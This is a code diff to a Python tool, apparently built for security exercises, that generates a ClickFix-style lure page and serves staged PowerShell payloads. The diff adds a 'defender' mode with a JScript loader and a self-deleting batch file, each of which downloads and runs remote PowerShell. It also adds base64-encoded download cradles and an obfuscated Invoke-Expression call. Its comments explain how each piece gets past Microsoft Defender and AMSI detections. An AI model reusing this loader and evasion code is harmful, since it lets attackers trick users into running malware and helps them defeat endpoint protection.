@@ -43,6 +43,7 @@ _weapon_flags = {
     'unhook': False,     # Restore pristine ntdll.dll .text from disk (strip EDR hooks)
     'mitigation': False, # Block non-Microsoft DLL loads (ProcessSignaturePolicy)
     'lolbin': False,     # Serve stage1 as HTA; clipboard command becomes mshta
+    'defender': False,   # JScript loader: bypass Defender ClickFix detection
 }
 
 # Legacy level accessor for backward compat (read-only summary)
@@ -370,6 +371,7 @@ def _string_break_ps1(text):
 
 
 _CRADLE_RE = re.compile(r'let PAYLOAD_COMMAND = `[^`]+`;')
+_ATTACK_MODE_RE = re.compile(r"let ATTACK_MODE = '[^']+';")
 _STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
 
 # The participant page explicitly instructs users to paste into the Windows
@@ -466,11 +468,31 @@ def _apply_cradle_evasion():
     else:
         _remove_stage0()
 
-    if _weapon_flags['lolbin']:
+    if _weapon_flags['defender']:
+        _remove_loader_js()
+        _remove_run_cmd()
+        _remove_stage1_hta()
+        if needs_stage0:
+            # Inline stage0 content directly into the encoded command.
+            # A two-stage download (encoded cmd → stage0 → stage1) fails
+            # because AMSI scans stage0 and blocks the bypass code before
+            # it can execute.  Inlining runs everything in one script block
+            # under -EncodedCommand, and Terminal has no character limit.
+            cmd = _generate_stage0(url).rstrip('\n')
+            _remove_stage0()
+        else:
+            cmd = f'iex(iwr {url})'
+        enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
+    elif _weapon_flags['lolbin']:
+        _remove_loader_js()
+        _remove_run_cmd()
         _write_stage1_hta(url, needs_stage0)
         hta_url = url.replace('stage1.ps1', 'stage1.hta')
         new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
     else:
+        _remove_loader_js()
+        _remove_run_cmd()
         _remove_stage1_hta()
         if needs_stage0:
             stage0_url = url.replace('stage1.ps1', 'stage0.ps1')
@@ -484,6 +506,9 @@ def _apply_cradle_evasion():
                 f'`powershell -w hidden -c "iwr {url} -useb | iex"`;'
             )
     html = html[:m.start()] + new_line + html[m.end():]
+    mode = 'termfix' if _weapon_flags['defender'] else 'clickfix'
+    mode_line = f"let ATTACK_MODE = '{mode}';"
+    html = _ATTACK_MODE_RE.sub(mode_line, html)
     index.write_text(html)
     launch = _launch_diagnostics(new_line.split('`', 2)[1])
     print(f"[launch] {launch['message']}", flush=True)
@@ -506,13 +531,12 @@ def _obfuscate_cradle_download(url):
 def _obfuscate_cradle_execute(download_expr):
     """Wrap a download expression in an obfuscated execution sink.
 
-    Uses [scriptblock]::Create via a variable to avoid literal
-    scriptblock::Create appearing next to the download pattern.
+    Uses Invoke-Expression via format-operator alias to avoid literal
+    IEX or Invoke-Expression appearing next to the download pattern.
     The download expression contains semicolons between statements,
-    so it must be wrapped in $() to form a valid subexpression
-    inside the method call parentheses.
+    so it must be wrapped in $() to form a valid subexpression.
     """
-    return f"$s=[scriptblock];$s::Create($({download_expr})).Invoke()"
+    return f"& ('{'{'}0{'}'}{{1}}'-f'Invoke-Exp','ression') $({download_expr})"
 
 
 def _generate_stage0(stage1_url):
@@ -553,6 +577,55 @@ def _remove_stage0():
         p = ROOT / ('stage0' + suffix)
         if p.exists():
             p.unlink()
+
+
+def _generate_loader_js(download_url):
+    """Generate a JScript loader that downloads and executes PowerShell via env var.
+
+    Uses MSXML2.XMLHTTP to download the payload and stores it in a process
+    environment variable, avoiding disk writes that trigger Defender's
+    Fleisnam.E file scanner.  The initial curl + cscript delivery bypasses
+    Defender's ClickFix.ABA command-line pattern matching.
+    """
+    return (
+        'var x=new ActiveXObject("MSXML2.XMLHTTP");\n'
+        f'x.open("GET","{download_url}",false);\n'
+        'x.send();\n'
+        'var sh=new ActiveXObject("WScript.Shell");\n'
+        'var env=sh.Environment("Process");\n'
+        'env.Item("P")=x.responseText;\n'
+        'sh.Run("powershell -w 1 -ep bypass -c iex($env:P)",0);\n'
+    )
+
+
+def _remove_loader_js():
+    """Remove the served loader.js when Defender evasion is off."""
+    p = ROOT / 'loader.js'
+    if p.exists():
+        p.unlink()
+
+
+def _generate_run_cmd(download_url):
+    """Generate a batch file that downloads and runs the payload via PowerShell.
+
+    The clipboard command downloads this .cmd file and runs it.  This breaks
+    the download+execute pattern that Defender's ClickFix.ABA detects in the
+    initial cmd.exe command line — the .cmd file is a plain batch script,
+    and the PowerShell invocation happens in a child process one level
+    removed from the Run dialog.
+    """
+    return (
+        '@echo off\r\n'
+        f'powershell -w 1 -ep bypass -c "iex(iwr \'{download_url}\' -useb)"\r\n'
+        'del %~f0\r\n'
+    )
+
+
+def _remove_run_cmd():
+    """Remove the served run.cmd when Defender evasion is off."""
+    p = ROOT / 'run.cmd'
+    if p.exists():
+        p.unlink()
 
 
 # ── Weaponization helpers ────────────────────────────────────────────────
@@ -639,7 +712,9 @@ def _weapon_body_transforms(text):
 
 _STAGE0_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage0\.ps1)""")
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
-_ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
+_LOADER_JS_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/loader\.js)""")
+_RUN_CMD_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/run\.cmd)""")
+_ENC_PAYLOAD_RE = re.compile(r'-e(?:nc)?\s+([A-Za-z0-9+/=]+)')
 
 
 def _current_stage1_url(cradle_text):
@@ -653,6 +728,12 @@ def _current_stage1_url(cradle_text):
     m = _STAGE1_HTA_URL_RE.search(cradle_text)
     if m:
         return m.group(1).replace('stage1.hta', 'stage1.ps1')
+    m = _LOADER_JS_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('loader.js', 'stage1.ps1')
+    m = _RUN_CMD_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('run.cmd', 'stage1.ps1')
     m = _ENC_PAYLOAD_RE.search(cradle_text)
     if m:
         try:
@@ -660,6 +741,9 @@ def _current_stage1_url(cradle_text):
             url_m = _STAGE1_URL_RE.search(decoded)
             if url_m:
                 return url_m.group(1)
+            url_m = _STAGE0_URL_RE.search(decoded)
+            if url_m:
+                return url_m.group(1).replace('stage0.ps1', 'stage1.ps1')
         except Exception:
             pass
     return None
@@ -698,6 +782,14 @@ def _remove_stage1_hta():
 
 def _apply_all_transforms():
     """Apply current evasion + weaponization + difficulty to all served .ps1 files and the clipboard cradle."""
+    # Defender mode (TermFix) is incompatible with AMSI bypass, ETW patch,
+    # and LOLBin.  AMSI scans -EncodedCommand content before execution, so
+    # reflection-based patches (amsiInitFailed, PSEtwLogProvider) trigger
+    # PsAttack.B before they can take effect.
+    if _weapon_flags['defender']:
+        _evasion_flags['amsi'] = False
+        _evasion_flags['etw'] = False
+        _weapon_flags['lolbin'] = False
     transforms_active = (
         any(_evasion_flags.values())
         or any(_weapon_flags.values())
@@ -714,12 +806,13 @@ def _apply_all_transforms():
         source = orig.read_text()
         source = _weapon_body_transforms(source)
         source = _evasion_body_transforms(source)
+        header = _weapon_header() + _evasion_header()
+        source = _insert_header(source, header)
         if _difficulty == 'hard':
             source = _strip_ps1_comments(source)
         elif _difficulty == 'extra-hard':
             source = _obfuscate_ps1(source)
-        header = _weapon_header() + _evasion_header()
-        ps1.write_text(_insert_header(source, header))
+        ps1.write_text(source)
     _apply_cradle_evasion()
 
 
